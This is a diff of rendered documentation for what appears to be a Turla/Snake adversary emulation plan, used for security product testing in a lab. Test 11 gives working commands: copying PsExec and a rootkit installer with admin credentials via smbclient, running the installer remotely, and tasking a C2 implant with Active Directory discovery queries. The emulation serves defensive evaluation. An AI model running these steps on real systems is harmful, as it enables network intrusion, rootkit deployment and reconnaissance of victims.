-<li><a href="https://github.com/hfiref0x/TDL" class="outbound" target="_blank"><span>Report 27: GitHub- hfiref0x/TDL</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://www.coresecurity.com/core-labs/advisories/virtualbox-privilege-escalation-vulnerability" class="outbound" target="_blank"><span>Report 28: CoreLabs- VirtualBox Privilege Escalation</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://unit42.paloaltonetworks.com/acidbox-rare-malware/" class="outbound" target="_blank"><span>Report 29: Unit42- Acidbox</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2014/08/20082358/uroburos.pdf" class="outbound" target="_blank"><span>Report 9: Securelist/Artemon- Uroburos</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://artemonsecurity.com/snake_whitepaper.pdf" class="outbound" target="_blank"><span>Report 10: BAE/Artemon- Snake</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://public.gdatasoftware.com/Web/Content/INT/Blog/2014/02_2014/documents/GData_Uroburos_RedPaper_EN_v1.pdf" class="outbound" target="_blank"><span>Report 11: GData- Uroburos</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://www.circl.lu/pub/tr-25/" class="outbound" target="_blank"><span>Report 12: CIRCL- TR-25</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://www.gdatasoftware.com/blog/2014/03/23966-uroburos-deeper-travel-into-kernel-protection-mitigation" class="outbound" target="_blank"><span>Report 13: GData- Kernel Protection Mitigation</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://www.gdatasoftware.com/blog/2014/06/23953-analysis-of-uroburos-using-windbg" class="outbound" target="_blank"><span>Report 14: GData- using WinDbg</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://www.gdatasoftware.com/blog/2015/01/23926-analysis-of-project-cobra" class="outbound" target="_blank"><span>Report 16: GData- Project Cobra</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://blog.tetrane.com/2019/Analysis-Uroburos-Malware-REVEN.html" class="outbound" target="_blank"><span>Report 17: Tetrane- Uroburos with REVEN</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://blog.talosintelligence.com/2014/04/snake-campaign-few-words-about-uroburos.html" class="outbound" target="_blank"><span>Report 18: Talos- Snake Campaign</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://www.lastline.com/labsblog/dissecting-turla-rootkit-malware-using-dynamic-analysis/" class="outbound" target="_blank"><span>Report 19: Lastline- Dissecting Turla Rootkit</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://www.lastline.com/labsblog/turla-apt-group-gives-their-kernel-exploit-a-makeover/" class="outbound" target="_blank"><span>Report 20: Lastline- Kernel Exploit Makeover</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://github.com/hfiref0x/TDL" class="outbound" target="_blank"><span>Report 27: GitHub- hfiref0x/TDL</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://www.coresecurity.com/core-labs/advisories/virtualbox-privilege-escalation-vulnerability" class="outbound" target="_blank"><span>Report 28: CoreLabs- VirtualBox Privilege Escalation</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://unit42.paloaltonetworks.com/acidbox-rare-malware/" class="outbound" target="_blank"><span>Report 29: Unit42- Acidbox</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
 </ul>
-<doc-anchor-target id="test-11-snake-lateral-movement-to-file-server">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#test-11-snake-lateral-movement-to-file-server">#</doc-anchor-trigger>
-        <span>Test 11: Snake Lateral Movement to File Server</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
+<h2 id="test-11-snake-lateral-movement-to-file-server">Test 11: Snake Lateral Movement to File Server</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
 <p>Test 11 emulates Turla using the discovered admin account to laterally move to the file server and install the Snake rootkit on it, and then
 using Powershell to perform Active Directory user, group, and computer discovery.</p>
 <hr>
-<doc-anchor-target id="-procedures-3">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-3">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> RDP into <code v-pre>berzas (10.100.30.204)</code> as <code v-pre>EgleAdmin</code>:</p>
+<h3 id="-procedures-3"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> RDP into <code translate="no" v-pre>berzas (10.100.30.204)</code> as <code translate="no" v-pre>EgleAdmin</code>:</p>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| nk\EgleAdmin  | Producer1! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -690,39 +631,42 @@ using Powershell to perform Active Directory user, group, and computer discovery
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
 <li>Close any spurious windows</li>
 </ul>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your Kali C2 server</p>
 <ul>
-<li>From your <code v-pre>smbclient</code> Kali terminal tab, copy PsExec and the second Snake installer to <code v-pre>Azuolas</code>.</li>
+<li>From your <code translate="no" v-pre>smbclient</code> Kali terminal tab, copy PsExec and the second Snake installer to <code translate="no" v-pre>Azuolas</code>.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-3-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">smbclient -U 'nk\EgleAdmin'%'Producer1!' //10.100.40.103/c$ -c 'put /opt/day2/turla/Resources/payloads/snake/PsExec.exe Windows\System32\file_svc_mgr.exe'
 smbclient -U 'nk\EgleAdmin'%'Producer1!' //10.100.40.103/c$ -c 'put /opt/day2/turla/Resources/payloads/snake/installer_v2.exe Windows\System32\cmu_svc_v2.exe'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code v-pre>Azuolas (10.100.40.103)</code> as <code v-pre>Egle</code> and look for indications of vendor blocking activity.</p>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code translate="no" v-pre>Azuolas (10.100.40.103)</code> as <code translate="no" v-pre>Egle</code> and look for indications of vendor blocking activity.</p>
 <ul>
-<li><p>Open File Explorer and browse to <code v-pre>C:\Windows\System32</code>. Order files by date.</p>
+<li>
+<p>Open File Explorer and browse to <code translate="no" v-pre>C:\Windows\System32</code>. Order files by date.</p>
 </li>
-<li><p>In the <span class="docs-emoji">&#x2757;</span> <code v-pre>EgleAdmin</code> Powershell terminal, run the following command to execute PsExec, which will run the Snake installer on the file server <code v-pre>berzas</code>:</p>
+<li>
+<p>In the <span class="docs-emoji">&#x2757;</span> <code translate="no" v-pre>EgleAdmin</code> Powershell terminal, run the following command to execute PsExec, which will run the Snake installer on the file server <code translate="no" v-pre>berzas</code>:</p>
 </li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-3-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-powershell"><code v-pre class="language-powershell">C:\Windows\System32\file_svc_mgr.exe \\berzas -accepteula -s -c &quot;C:\Windows\System32\cmu_svc_v2.exe&quot;</code></pre>
 </doc-codeblock></div>
 <ul>
-<li>Check both the <code v-pre>Egle</code> and <code v-pre>EgleAdmin</code> RDP windows for indications of the vendor blocking the activity.</li>
+<li>Check both the <code translate="no" v-pre>Egle</code> and <code translate="no" v-pre>EgleAdmin</code> RDP windows for indications of the vendor blocking the activity.</li>
 </ul>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code v-pre>berzas (10.100.30.204)</code> as <code v-pre>EgleAdmin</code></p>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code translate="no" v-pre>berzas (10.100.30.204)</code> as <code translate="no" v-pre>EgleAdmin</code></p>
 <ul>
-<li>Open Edge and navigate to <a href="https://www.google.com">https://www.google.com</a>. Perform a search on <code v-pre>File server configuration best practices</code>, but don&#x27;t click on any results.</li>
+<li>Open Edge and navigate to <a href="https://www.google.com">https://www.google.com</a>. Perform a search on <code translate="no" v-pre>File server configuration best practices</code>, but don&#x27;t click on any results.</li>
 </ul>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Check the Kali C2 server terminal window and verify that a new implant session is beaconing back to the C2 server.</p>
 <ul>
-<li>From your lower Kali C2 control server terminal window, task Snake to check if the <code v-pre>ActiveDirectory</code> PowerShell module is installed.</li>
+<li>From your lower Kali C2 control server terminal window, task Snake to check if the <code translate="no" v-pre>ActiveDirectory</code> PowerShell module is installed.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-3-code-3" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 5054474d50435a51404b '{&quot;type&quot;: 2, &quot;command&quot;: &quot;$ProgressPreference = \&quot;SilentlyContinue\&quot;; Get-Module -ListAvailable -Name ActiveDirectory&quot;}'</code></pre>
 </doc-codeblock></div>
 <p><span class="docs-emoji">&#x2757;</span> Verify that you see output. If the implant returns empty output, please contact your lead.</p>
@@ -730,45 +674,40 @@ smbclient -U 'nk\EgleAdmin'%'Producer1!' //10.100.40.103/c$ -c 'put /opt/day2/tu
 <li>Wait 1 minute before tasking Snake to collect a list of Active Directory groups containing the word &quot;management&quot;,
 as members of these groups will likely have elevated permissions on the network.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-3-code-4" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 5054474d50435a51404b '{&quot;type&quot;: 2, &quot;command&quot;: &quot;$ProgressPreference = \&quot;SilentlyContinue\&quot;; Import-Module ActiveDirectory; Get-ADGroup -Filter * | Where-Object Name -Match \&quot;management\&quot; | Select Name&quot;}'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x2757;</span> Verify that <code v-pre>Server Management</code> is included in the results.</p>
+<p><span class="docs-emoji">&#x2757;</span> Verify that <code translate="no" v-pre>Server Management</code> is included in the results.</p>
 <ul>
-<li>Wait 1 minute before tasking Snake to obtain the usernames of accounts within the <code v-pre>Server Management</code> domain group. This will instruct Turla on users to target next.</li>
+<li>Wait 1 minute before tasking Snake to obtain the usernames of accounts within the <code translate="no" v-pre>Server Management</code> domain group. This will instruct Turla on users to target next.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-3-code-5" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 5054474d50435a51404b '{&quot;type&quot;: 2, &quot;command&quot;: &quot;$ProgressPreference = \&quot;SilentlyContinue\&quot;; Import-Module ActiveDirectory; Get-ADGroupMember -Identity \&quot;Server Management\&quot; | Select Name,SamAccountName&quot;}'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x2757;</span> Verify that <code v-pre>ZilvinasAdmin</code> shows up in the list of accounts.</p>
+<p><span class="docs-emoji">&#x2757;</span> Verify that <code translate="no" v-pre>ZilvinasAdmin</code> shows up in the list of accounts.</p>
 <ul>
-<li>Wait 1 minute before tasking Snake to obtain the usernames of accounts within the <code v-pre>Domain Admins</code> domain group.</li>
+<li>Wait 1 minute before tasking Snake to obtain the usernames of accounts within the <code translate="no" v-pre>Domain Admins</code> domain group.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-3-code-6" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 5054474d50435a51404b '{&quot;type&quot;: 2, &quot;command&quot;: &quot;$ProgressPreference = \&quot;SilentlyContinue\&quot;; Import-Module ActiveDirectory; Get-ADGroupMember -Identity \&quot;Domain Admins\&quot; | Select Name,SamAccountName&quot;}'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x2757;</span> Verify that <code v-pre>ZilvinasAdmin</code> shows up in the list of accounts.</p>
+<p><span class="docs-emoji">&#x2757;</span> Verify that <code translate="no" v-pre>ZilvinasAdmin</code> shows up in the list of accounts.</p>
 <ul>
 <li>Wait 1 minute before tasking Snake to discover domain users. Ensure
-<code v-pre>Zilvinas</code> and <code v-pre>ZilvinasAdmin</code> appear in the output.</li>
+<code translate="no" v-pre>Zilvinas</code> and <code translate="no" v-pre>ZilvinasAdmin</code> appear in the output.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-3-code-7" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 5054474d50435a51404b '{&quot;type&quot;: 2, &quot;command&quot;: &quot;$ProgressPreference = \&quot;SilentlyContinue\&quot;; Import-Module ActiveDirectory; Get-ADUser -Filter {LastLogonDate -ne 0} -Properties * | Select Name,SamAccountName&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Finally, wait 1 minute before tasking Snake to obtain a list of domain computers and some of their information (IP addresses, DNS names, and description).</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-3-code-8" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 5054474d50435a51404b '{&quot;type&quot;: 2, &quot;command&quot;: &quot;$ProgressPreference = \&quot;SilentlyContinue\&quot;; Import-Module ActiveDirectory; Get-ADComputer -Filter * -Properties * | Select Name,DnsName,IPv4Address,Description&quot;}'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x2757;</span> Ensure that <code v-pre>Zilvinas' Workstation</code> appears in the <code v-pre>Description</code> field for <code v-pre>uosis</code></p>
+<p><span class="docs-emoji">&#x2757;</span> Ensure that <code translate="no" v-pre>Zilvinas' Workstation</code> appears in the <code translate="no" v-pre>Description</code> field for <code translate="no" v-pre>uosis</code></p>
 <hr>
-<doc-anchor-target id="moyai-source-code-3">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-3">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-3"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li><a href="../../../resources/snake/snakeinstaller/">Snake Installer</a>
 <ul>
@@ -801,31 +740,19 @@ as members of these groups will likely have elevated permissions on the network.
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-3">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-3">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-3"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li><a href="https://artemonsecurity.com/snake_whitepaper.pdf">https://artemonsecurity.com/snake_whitepaper.pdf</a></li>
 </ul>
-<doc-anchor-target id="test-12-credential-dumping-lateral-movement-and-persistence">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#test-12-credential-dumping-lateral-movement-and-persistence">#</doc-anchor-trigger>
-        <span>Test 12: Credential Dumping, Lateral Movement, and Persistence</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
+<h2 id="test-12-credential-dumping-lateral-movement-and-persistence">Test 12: Credential Dumping, Lateral Movement, and Persistence</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
